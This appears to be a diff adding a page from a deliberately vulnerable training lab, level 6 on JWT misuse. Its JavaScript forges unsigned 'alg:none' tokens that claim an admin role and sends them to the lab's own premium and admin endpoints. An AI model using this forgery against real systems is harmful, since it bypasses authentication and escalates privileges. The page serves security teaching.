@@ -1,0 +1,296 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Level 6 - JWT Misuse</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body { font-family: monospace; background: #0d0d0d; color: #e0e0e0; }
+    header { background: #111; border-bottom: 1px solid #333; padding: 12px 24px; display: flex; justify-content: space-between; }
+    header a { color: #00ff88; text-decoration: none; font-size: 0.85rem; }
+    .container { max-width: 900px; margin: 0 auto; padding: 24px 16px; }
+    h2 { color: #00ff88; margin-bottom: 8px; }
+    .subtitle { color: #666; margin-bottom: 24px; font-size: 0.85rem; }
+    .panel { background: #1a1a1a; border: 1px solid #333; border-radius: 6px; padding: 20px; margin-bottom: 16px; }
+    .panel h3 { color: #fff; margin-bottom: 12px; font-size: 0.95rem; }
+    label { display: block; margin-bottom: 4px; color: #aaa; font-size: 0.82rem; }
+    input, select, textarea { width: 100%; background: #111; border: 1px solid #333; color: #fff; padding: 8px; border-radius: 4px; margin-bottom: 12px; font-family: monospace; font-size: 0.9rem; }
+    .btn { background: #00ff88; color: #000; border: none; padding: 8px 18px; border-radius: 4px; cursor: pointer; font-family: monospace; font-weight: bold; }
+    .btn:hover { background: #00cc70; }
+    .btn-red { background: #ff4444; color: #fff; }
+    .btn-purple { background: #cc44ff; color: #fff; }
+    .console { background: #0a0a0a; border: 1px solid #222; border-radius: 4px; padding: 14px; font-size: 0.78rem; color: #aaa; white-space: pre-wrap; min-height: 80px; max-height: 300px; overflow-y: auto; margin-top: 12px; }
+    .hint { background: #111; border-left: 3px solid #ffaa00; padding: 10px 14px; margin-bottom: 16px; font-size: 0.82rem; color: #ffaa00; }
+    .flag { background: #001a0d; border: 1px solid #00ff88; border-radius: 4px; padding: 10px; color: #00ff88; font-weight: bold; margin-top: 8px; }
+    .grid2 { display: grid; grid-template-columns: 1fr 1fr; gap: 16px; }
+    .code-block { background: #0a0a0a; border: 1px solid #222; border-radius: 4px; padding: 12px; font-size: 0.78rem; color: #88ccff; white-space: pre-wrap; margin-bottom: 12px; }
+    .err { color: #ff6666; }
+    .ok { color: #00ff88; }
+    textarea { min-height: 80px; resize: vertical; }
+  </style>
+</head>
+<body>
+
+<header>
+  <span style="color:#00ff88; font-weight:bold;">Level 6 — JWT Misuse</span>
+  <a href="index.html">← Lab Home</a>
+</header>
+
+<div class="container">
+  <h2>Level 6 — JWT Misuse</h2>
+  <p class="subtitle">Exploit weak JWT validation. Forge tokens with alg:none to escalate privileges.</p>
+
+  <div class="hint">
+    JWT tokens have a header, payload, signature. What if the algorithm said "none"? What if you changed role to "admin"?
+  </div>
+
+  <!-- Token Inspector -->
+  <div class="panel">
+    <h3>Token Inspector</h3>
+    <p style="color:#aaa; font-size:0.82rem; margin-bottom:12px;">Decodes your current JWT from localStorage and fetches your profile from the server.</p>
+    <button class="btn" onclick="inspectToken()">Inspect Current Token</button>
+    <div class="console" id="console-inspect">// Click to decode your JWT and fetch /api/level6/info</div>
+  </div>
+
+  <!-- Forge a Token -->
+  <div class="panel">
+    <h3>Forge a Token</h3>
+
+    <p style="color:#aaa; font-size:0.82rem; margin-bottom:10px;">How to craft an alg:none JWT manually:</p>
+    <div class="code-block">// How to forge alg:none JWT manually:
+header  = btoa(JSON.stringify({alg:"none",typ:"JWT"})).replace(/=/g,"")
+payload = btoa(JSON.stringify({userId:"user-001",username:"alice",role:"admin",iat:...})).replace(/=/g,"")
+token   = header + "." + payload + "."
+// The empty third segment = no signature — server must reject this!</div>
+
+    <label>Custom JWT to submit:</label>
+    <textarea id="forged-token" placeholder="Paste or build a forged JWT here..."></textarea>
+
+    <div style="display:flex; gap:10px; flex-wrap:wrap;">
+      <button class="btn" onclick="buildAlgNoneToken()">Build alg:none Token</button>
+      <button class="btn btn-red" onclick="submitForgedToken()">Submit Forged Token</button>
+    </div>
+    <div class="console" id="console-forge">// Responses will appear here</div>
+  </div>
+
+  <!-- Premium Access Test -->
+  <div class="panel">
+    <h3>Premium Access Test</h3>
+    <p style="color:#aaa; font-size:0.82rem; margin-bottom:12px;">Tests GET /api/level6/premium using the token in the forge textarea above.</p>
+    <button class="btn btn-purple" onclick="testPremium()">Test Premium Access</button>
+    <div class="console" id="console-premium">// GET /api/level6/premium response will appear here</div>
+  </div>
+
+  <!-- Admin Panel Test -->
+  <div class="panel">
+    <h3>Admin Panel Test</h3>
+    <p style="color:#aaa; font-size:0.82rem; margin-bottom:12px;">Tests GET /api/level6/admin-panel using the token in the forge textarea above.</p>
+    <button class="btn btn-red" onclick="testAdminPanel()">Test Admin Panel Access</button>
+    <div class="console" id="console-admin">// GET /api/level6/admin-panel response will appear here</div>
+  </div>
+
+  <!-- Verify Token -->
+  <div class="panel">
+    <h3>Verify Token</h3>
+    <p style="color:#aaa; font-size:0.82rem; margin-bottom:12px;">POST /api/level6/verify-token — let the server attempt to verify your forged token.</p>
+    <button class="btn" onclick="verifyToken()">Verify Token (Server-Side)</button>
+    <div class="console" id="console-verify">// POST /api/level6/verify-token response will appear here</div>
+  </div>
+
+</div>
+
+<script>
+  // -------------------------------------------------------
+  // Helpers
+  // -------------------------------------------------------
+  function getToken() {
+    return localStorage.getItem('token') || '';
+  }
+
+  function getForgedToken() {
+    const t = document.getElementById('forged-token').value.trim();
+    return t || getToken();
+  }
+
+  function log(consoleId, data, isError) {
+    const el = document.getElementById(consoleId);
+    const prefix = isError ? '[ERROR] ' : '[OK] ';
+    const text = typeof data === 'object' ? JSON.stringify(data, null, 2) : String(data);
+    el.textContent = prefix + text;
+    el.className = 'console ' + (isError ? 'err' : 'ok');
+  }
+
+  function safeJSON(text) {
+    try { return JSON.parse(text); } catch { return text; }
+  }
+
+  async function apiFetch(url, options, consoleId) {
+    try {
+      const res = await fetch(url, options);
+      const data = safeJSON(await res.text());
+      if (res.status === 401 || res.status === 403) {
+        log(consoleId, `${res.status} Unauthorized/Forbidden.\nHint: You need a valid admin JWT. Forge one using the "Build alg:none Token" button above.\n\n` + JSON.stringify(data, null, 2), true);
+        return;
+      }
+      log(consoleId, data, !res.ok);
+    } catch (e) {
+      log(consoleId, 'Network error: ' + e.message, true);
+    }
+  }
+
+  // -------------------------------------------------------
+  // Decode JWT locally (no verification)
+  // -------------------------------------------------------
+  function decodeJWT(token) {
+    try {
+      const parts = token.split('.');
+      if (parts.length < 2) return null;
+      const decode = (str) => {
+        str = str.replace(/-/g, '+').replace(/_/g, '/');
+        while (str.length % 4) str += '=';
+        return JSON.parse(atob(str));
+      };
+      return {
+        header:  decode(parts[0]),
+        payload: decode(parts[1]),
+        signature: parts[2] || '(none)'
+      };
+    } catch {
+      return null;
+    }
+  }
+
+  // -------------------------------------------------------
+  // 1. Inspect Token
+  // -------------------------------------------------------
+  async function inspectToken() {
+    const token = getToken();
+    const el = document.getElementById('console-inspect');
+
+    if (!token) {
+      el.textContent = '[ERROR] No token found in localStorage.\nPlease log in first via the Lab Home.';
+      return;
+    }
+
+    const decoded = decodeJWT(token);
+    let output = '=== LOCAL DECODE ===\n';
+    if (decoded) {
+      output += 'Header:\n' + JSON.stringify(decoded.header, null, 2) + '\n\n';
+      output += 'Payload:\n' + JSON.stringify(decoded.payload, null, 2) + '\n\n';
+      output += 'Signature segment: ' + decoded.signature + '\n\n';
+    } else {
+      output += '(Could not decode token locally)\n\n';
+    }
+
+    output += '=== SERVER RESPONSE (GET /api/level6/info) ===\n';
+    try {
+      const res = await fetch('/api/level6/info', {
+        headers: { 'Authorization': `Bearer ${token}` }
+      });
+      const data = safeJSON(await res.text());
+      output += JSON.stringify(data, null, 2);
+      el.textContent = output;
+    } catch (e) {
+      output += 'Network error: ' + e.message;
+      el.textContent = output;
+    }
+  }
+
+  // -------------------------------------------------------
+  // 2. Build alg:none Forged Token
+  // -------------------------------------------------------
+  function buildAlgNoneToken() {
+    const token = getToken();
+    let userId = 'user-001';
+    let username = 'alice';
+
+    if (token) {
+      const decoded = decodeJWT(token);
+      if (decoded && decoded.payload) {
+        userId   = decoded.payload.userId   || decoded.payload.sub || userId;
+        username = decoded.payload.username || decoded.payload.name || username;
+      }
+    }
+
+    const header  = btoa(JSON.stringify({ alg: 'none', typ: 'JWT' })).replace(/=/g, '').replace(/\+/g, '-').replace(/\//g, '_');
+    const payload = btoa(JSON.stringify({
+      userId,
+      username,
+      role: 'admin',
+      iat: Math.floor(Date.now() / 1000),
+      exp: Math.floor(Date.now() / 1000) + 3600
+    })).replace(/=/g, '').replace(/\+/g, '-').replace(/\//g, '_');
+
+    const forged = header + '.' + payload + '.';
+    document.getElementById('forged-token').value = forged;
+
+    const el = document.getElementById('console-forge');
+    el.textContent = '[BUILT] alg:none token constructed:\n\nHeader:  ' +
+      JSON.stringify({ alg: 'none', typ: 'JWT' }) +
+      '\nPayload: ' + JSON.stringify({ userId, username, role: 'admin', iat: '...', exp: '...' }) +
+      '\n\nForged token:\n' + forged +
+      '\n\nNote: The third segment is empty — no signature. Submit it and see if the server accepts it!';
+  }
+
+  // -------------------------------------------------------
+  // 3. Submit Forged Token
+  // -------------------------------------------------------
+  async function submitForgedToken() {
+    const forged = document.getElementById('forged-token').value.trim();
+    if (!forged) {
+      log('console-forge', 'No token in textarea. Click "Build alg:none Token" first.', true);
+      return;
+    }
+    await apiFetch('/api/level6/token-lab', {
+      method: 'POST',
+      headers: {
+        'Content-Type': 'application/json',
+        'Authorization': `Bearer ${getToken()}`
+      },
+      body: JSON.stringify({ token: forged })
+    }, 'console-forge');
+  }
+
+  // -------------------------------------------------------
+  // 4. Premium Access
+  // -------------------------------------------------------
+  async function testPremium() {
+    const forged = getForgedToken();
+    await apiFetch('/api/level6/premium', {
+      headers: { 'Authorization': `Bearer ${forged}` }
+    }, 'console-premium');
+  }
+
+  // -------------------------------------------------------
+  // 5. Admin Panel
+  // -------------------------------------------------------
+  async function testAdminPanel() {
+    const forged = getForgedToken();
+    await apiFetch('/api/level6/admin-panel', {
+      headers: { 'Authorization': `Bearer ${forged}` }
+    }, 'console-admin');
+  }
+
+  // -------------------------------------------------------
+  // 6. Verify Token
+  // -------------------------------------------------------
+  async function verifyToken() {
+    const forged = document.getElementById('forged-token').value.trim();
+    if (!forged) {
+      log('console-verify', 'No token in textarea. Click "Build alg:none Token" first.', true);
+      return;
+    }
+    await apiFetch('/api/level6/verify-token', {
+      method: 'POST',
+      headers: {
+        'Content-Type': 'application/json',
+        'Authorization': `Bearer ${getToken()}`
+      },
+      body: JSON.stringify({ token: forged })
+    }, 'console-verify');
+  }
+</script>
+
+</body>
+</html>
